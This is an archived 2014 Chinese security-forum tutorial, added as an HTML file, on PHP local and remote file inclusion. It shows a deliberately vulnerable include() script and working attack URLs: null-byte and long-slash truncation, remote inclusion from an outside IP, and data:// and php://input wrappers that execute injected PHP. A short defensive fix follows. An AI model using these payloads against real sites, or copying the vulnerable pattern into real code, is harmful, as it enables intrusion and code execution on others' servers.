@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【PHP学习】文件包含的那些事</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【PHP学习】文件包含的那些事</h1>
+
+<div class="meta">
+
+作者：音符
+
+<br>
+
+发布时间：2014-04-27 14:53:32
+
+<br>
+
+浏览：7454
+
+&nbsp;&nbsp;
+
+评论：50
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【PHP学习】文件包含的那些事</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-04-27 14:53:32</span>
+<span class="meta_comments"><a href="articles-26571.html#comments">50</a></span>
+                        <span class="meta_author"><a href="members-profile-5639.html" title="音符" rel="author" class="article-meta-data"><i class="fa fa-user"></i>音符</a></span>
+                        <span class="meta_eyes">7454</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong><font face="Tahoma, sans-serif "><font style="font-size: 10pt">/*</font></font><font face="宋体 "><font style="font-size: 10pt">学习</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">PHP</font></font><font face="宋体 "><font style="font-size: 10pt">中，依然是搜索引擎加上个人实践的结果</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><br>
+**</font></font><font face="宋体 "><font style="font-size: 10pt">抛砖引玉</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">~</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><br>
+**Author </font></font><font face="宋体 "><font style="font-size: 10pt">音符</font></font></strong><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><strong><br>
+*/</strong><br>
+<br>
+<strong>0x00&nbsp;&nbsp;</strong></font></font><strong><font face="宋体 "><font style="font-size: 10pt">包含漏洞成因</font></font></strong><br>
+<font face="宋体 "><font style="font-size: 10pt">首先需要了解</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">include()</font></font><font face="宋体 "><font style="font-size: 10pt">函数与</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">require()</font></font><font face="宋体 "><font style="font-size: 10pt">函数，他们会将所包含的</font></font><font face="宋体 "><font style="font-size: 10pt">任何格式</font></font><font face="宋体 "><font style="font-size: 10pt">的文件以</font></font><font color="#000"><font face="Calibri, sans-serif "><font style="font-size: 14px"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">php</font></font></font></font></font><font face="宋体 "><font style="font-size: 10pt">形式执行。</font></font><br>
+<font face="宋体 "><font style="font-size: 10pt">两个函数功能基本相同，此外只有当所包含的文件不存在的时候才会体现两个函数的不同，如图。</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><div id="code0"><pre><code class="php">&lt;?php <br>
+echo "It is How include() run.\r\n";<br>
+include('no.no');<br>
+echo 'XDSEC';<br>
+<br>
+?&gt; <br>
+<br>
+<br>
+&lt;?php <br>
+echo "It is How require() run.\r\n";<br>
+require('no.no');<br>
+echo 'XDSEC';<br>
+<br>
+?&gt;</code></pre></div></font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042714342ea0b94e0e77f3ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042714342ea0b94e0e77f3ae.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font><br>
+<font face="Tahoma, sans-serif "><font style="font-size: 10pt"><font face="宋体 "><font style="font-size: 10pt">很清楚，如果是</font></font><font style="font-size: 10pt">include</font><font face="宋体 "><font style="font-size: 10pt">的话，只会返回一个</font></font><font style="font-size: 10pt">warning</font><font face="宋体 "><font style="font-size: 10pt">，后续代码可以继续执行，然后如果是</font></font><font style="font-size: 10pt">require</font><font face="宋体 "><font style="font-size: 10pt">的话，则返回一个致命错误，脚本停止执行。</font></font><br>
+<font face="宋体 "><font style="font-size: 10pt">此外，与此相似的还有</font></font><font color="#000"><font face="Calibri, sans-serif "><font style="font-size: 14px"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">require_once</font></font></font></font></font><font style="font-size: 10pt">(),include_once()</font><font face="宋体 "><font style="font-size: 10pt">两个函数，效果大同小异。</font></font><font style="font-size: 10pt"><br>
+<br>
+<strong>0x10 How to use</strong><br>
+<strong>test.php:</strong><div id="code1"><pre><code class="php">&lt;?php <br>
+$content = $_GET['content'];<br>
+include($content);<br>
+?&gt; </code></pre></div><strong>0x11 </strong></font><strong><font face="宋体 "><font style="font-size: 10pt">包含已上传文件</font></font></strong><font style="font-size: 10pt"><br>
+Usage:test.php?content=../upload/x.jpg<br>
+</font><font face="宋体 "><font style="font-size: 10pt">适用于存在上传，但是无法上传可执行脚本的情况下，结果如图。</font></font></font></font><br>
+<font face="Tahoma, sans-serif "><font style="font-size: 10pt"><font face="宋体 "><font style="font-size: 10pt"><br>
+</font></font></font></font><br>
+<font face="Tahoma, sans-serif "><font style="font-size: 10pt"><font style="font-size: 10pt"><strong>0x12 </strong></font><strong><font face="宋体 "><font style="font-size: 10pt">包含截断</font></font></strong><br>
+<font face="宋体 "><font style="font-size: 10pt">然而在实战中，我们遇到的代码可能是这样的</font></font><font style="font-size: 10pt"><br>
+include($content."htm");&nbsp;&nbsp;//</font><font face="宋体 "><font style="font-size: 10pt">上例结果则包含</font></font><font style="font-size: 10pt">x.jpg.htm</font><br>
+<font face="宋体 "><font style="font-size: 10pt">这就需要利用到</font></font><font style="font-size: 10pt">%00</font><font face="宋体 "><font style="font-size: 10pt">截断，我们知道字符串以</font></font><font style="font-size: 10pt">\0</font><font face="宋体 "><font style="font-size: 10pt">为结束符，那么</font></font><font style="font-size: 10pt">include</font><font face="宋体 "><font style="font-size: 10pt">函数只能读取到</font></font><font style="font-size: 10pt">x.jpg</font><font face="宋体 "><font style="font-size: 10pt">正是我们上传的文件。</font></font><font style="font-size: 10pt"><br>
+Usage:<br>
+ <br>
+</font><font face="宋体 "><font style="font-size: 10pt">但是这个是当</font></font><font color="#000"><font face="Calibri, sans-serif "><font style="font-size: 14px"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">gpc</font></font></font></font></font><font style="font-size: 10pt">=off</font><font face="宋体 "><font style="font-size: 10pt">的时候我们可以用</font></font><font style="font-size: 10pt">%00</font><font face="宋体 "><font style="font-size: 10pt">截断。</font></font><br>
+<font face="宋体 "><font style="font-size: 10pt">但是当</font></font><font color="#000"><font face="Calibri, sans-serif "><font style="font-size: 14px"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">gpc</font></font></font></font></font><font style="font-size: 10pt">=ON</font><font face="宋体 "><font style="font-size: 10pt">时，</font></font><font style="font-size: 10pt">%00</font><font face="宋体 "><font style="font-size: 10pt">会被转义，我们需要其他方法，有资料显示可以用</font></font><font style="font-size: 10pt">/</font><font face="宋体 "><font style="font-size: 10pt">截断，但是需要一定长度的</font></font><font style="font-size: 10pt">/</font><font face="宋体 "><font style="font-size: 10pt">，所以我们写一个脚本来测试，当存在多少个</font></font><font style="font-size: 10pt">/</font><font face="宋体 "><font style="font-size: 10pt">时可以截断后面的字符。</font></font><br>
+<font style="font-size: 10pt"><div id="code2"><pre><code class="php">&lt;?php <br>
+$content = 'x.jpg';<br>
+for($i=1;$i&lt;=1000;$i++){<br>
+&nbsp;&nbsp;$content .="/";<br>
+$a = @include($content.".htm");&nbsp;&nbsp;//包含错误则不回显<br>
+if($a == 1){<br>
+&nbsp;&nbsp;echo $i;&nbsp; &nbsp; //包含成功时返回/个数<br>
+}<br>
+}</code></pre></div></font><font face="宋体 "><font style="font-size: 10pt">于是乎</font></font><font style="font-size: 10pt"><br>
+Usage:</font><font color="#000"><font face="Calibri, sans-serif "><font style="font-size: 14px"> <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Ftest.php%3Fcontent%3Dx.jpg%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F" target="_blank"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">http://127.0.0.1/test.php?content=x.jpg//////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////</font></font></a></font></font></font><font style="font-size: 10pt">&nbsp; &nbsp;(230</font><font face="宋体 "><font style="font-size: 10pt">个</font></font><font style="font-size: 10pt">/)</font></font></font><br>
+<font face="Tahoma, sans-serif "><font style="font-size: 10pt"><font style="font-size: 10pt"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042714345532506fea24144d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042714345532506fea24144d.png" class="size-full visible animated" width="480px"></a></div><br>
+</font></font></font><br>
+<font face="Tahoma, sans-serif "><font style="font-size: 10pt"><font style="font-size: 10pt"><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 "><font style="font-size: 10pt">以上就是常见的</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">LFI</font></font><font face="宋体 "><font style="font-size: 10pt">（</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">Local File Inclusion</font></font><font face="宋体 "><font style="font-size: 10pt">）的方法，另外，当</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">allow_url_fopen</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"> = On</font></font><font face="宋体 "><font style="font-size: 10pt">并且</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">allow_url_include</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"> = On</font></font><font face="宋体 "><font style="font-size: 10pt">时，则可以包含远程文件。</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="Tahoma, sans-serif "><font style="font-size: 10pt"> </font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="Tahoma, sans-serif "><font style="font-size: 10pt"><strong>0x13 RFI</strong></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 "><font style="font-size: 10pt">利用于不可上传文件时。</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt"></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">Usage:</font></font> <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Ftest.php%3Fcontent%3Dhttp%3A%2F%2F10.11.221.133%2Fx.jpg%2500" target="_blank"><font face="Tahoma, sans-serif "><font style="font-size: 10pt">http://127.0.0.1/test.php?content=http://10.11.221.133/x.jpg%00</font></font></a><font face="Tahoma, sans-serif "><font style="font-size: 10pt"></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 "><font style="font-size: 10pt">更多的，当</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">gpc</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">=on</font></font><font face="宋体 "><font style="font-size: 10pt">时，</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">RFI</font></font><font face="宋体 "><font style="font-size: 10pt">可以用</font></font><font face="Tahoma, sans-serif "><font style="font-size: 10pt">?</font></font><font face="宋体 "><font style="font-size: 10pt">来截断，如图。</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 "><font style="font-size: 10pt"></font></font></p><div class="wp-caption aligncenter"><font face="宋体 "><font style="font-size: 10pt"><a href="https://www.t00ls.com/attachments/month_1404/1404271434177a9de33b232bbe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404271434177a9de33b232bbe.png" class="size-full visible animated" width="480px"></a></font></font></div><font face="宋体 "><font style="font-size: 10pt"><br>
+</font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">当然，如果有如下过滤</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code3"><pre><code class="php">&lt;?php<br>
+$content = $_GET['content'];<br>
+if (strrpos($content, "http")===false) {<br>
+&nbsp;&nbsp;include($content.".htm");<br>
+}<br>
+else {<br>
+&nbsp;&nbsp;echo "Wrong File!";<br>
+}<br>
+?&gt;</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">限制了</font>CONTENT<font face="宋体 ">中不能出现</font>http<font face="宋体 ">字样，那么就无法远程包含了。另有绕过方法。</font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>0x14 PHP<font face="宋体 ">伪协议</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">关于</font>php<font face="宋体 ">封装协议的内容，请查阅</font>php<font face="宋体 ">手册相关。</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">在此只是举出几例应用。</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">PHP 5.2<font face="宋体 ">起，可以用</font>data://<font face="宋体 ">封装数据流</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">Usage: <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Ftest.php%3Fcontent%3Ddata%3A%2F%2Ftext%2Fplain%2C%253c%3Fphp%2520phpinfo%28%29" target="_blank">http://127.0.0.1/test.php?content=data://text/plain,&lt;?php%20phpinfo()</a>;?&gt;</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042714345d1b0b4af12c27b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042714345d1b0b4af12c27b5.png" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">自</font><font face="Verdana, sans-serif "> PHP 4.3.0 </font><font face="宋体 ">起支持</font><br>
+<font face="Courier "><font style="font-size: 12pt">php://output</font></font><br>
+<font face="宋体 ">和</font><br>
+<font face="Courier "><font style="font-size: 12pt">php://input,</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12pt">而利用</font><font face="Courier "><font style="font-size: 12pt">php://input</font></font><font style="font-size: 12pt">输入流，则相当于拿到一个可以任意执行的漏洞。</font><font face="Courier "><font style="font-size: 12pt"></font></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="Courier "><font style="font-size: 12pt">Usage:</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="Courier "><font style="font-size: 12pt"></font></font></p><div class="wp-caption aligncenter"><font face="Courier "><font style="font-size: 12pt"><a href="https://www.t00ls.com/attachments/month_1404/1404271434fc15538bc8acf705.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404271434fc15538bc8acf705.png" class="size-full visible animated" width="480px"></a></font></font></div><font face="Courier "><font style="font-size: 12pt"><br>
+</font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 ">只要我们输入流提交任意命令都会当成一个</font>php<font face="宋体 ">语句来执行。猥琐的利用。</font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>0x15 etc</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">Apache<font face="宋体 ">日志包含，系统文件包含，目录遍历。。。各种牛逼漏洞不明觉厉，可惜是</font>linux<font face="宋体 ">下的，我对</font>linux<font face="宋体 ">不了解，就不班门弄斧了，等待各位来补充。</font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">0x20 How To fix it</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code4"><pre><code class="php">&lt;?php<br>
+$content = $_GET['content'];<br>
+if (strrpos($content, "..")===false) {<br>
+&nbsp;&nbsp;include("temp/".$content.".htm");<br>
+}<br>
+else {<br>
+&nbsp;&nbsp;echo "Wrong File!";<br>
+}<br>
+?&gt;</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="宋体 "><font style="font-size: 10pt">预先将要包含的文件放入一个</font></font><font style="font-size: 10pt">temp</font><font face="宋体 "><font style="font-size: 10pt">文件夹，这样</font></font><font style="font-size: 10pt">RFI</font><font face="宋体 "><font style="font-size: 10pt">跟伪协议都行不通了，然后禁止</font></font><font style="font-size: 10pt">content</font><font face="宋体 "><font style="font-size: 10pt">中出现</font></font><font style="font-size: 10pt">..</font><font face="宋体 "><font style="font-size: 10pt">来禁止跳到其他目录</font></font><font style="font-size: 10pt">.</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">PS:<font face="宋体 ">这个脚本是我自己写的，有错的话希望大家不吝赐教（求绕过，求爆草）。</font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>Reffer</strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><a href="https://www.t00ls.com/viewthread.php?tid=22603&amp;highlight=%E5%8C%85%E5%90%AB" target="_blank">https://www.t00ls.com/viewthread.php?tid=22603&amp;highlight=%E5%8C%85%E5%90%AB</a></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.csdn.net%2Fcnbird2008%2Farticle%2Fdetails%2F8520667" target="_blank">http://blog.csdn.net/cnbird2008/article/details/8520667</a></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.2cto.com%2FArticle%2F201304%2F201062.html" target="_blank">http://www.2cto.com/Article/201304/201062.html</a></p></font></font></font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/56/39_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5639.html"><span>音符</span></a><span class="posts">35篇文章</span><span class="posts">806篇回复</span><span class="verify"><img src="/images/certification.png" alt="西安电子科技大学 学生" title="西安电子科技大学 学生"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
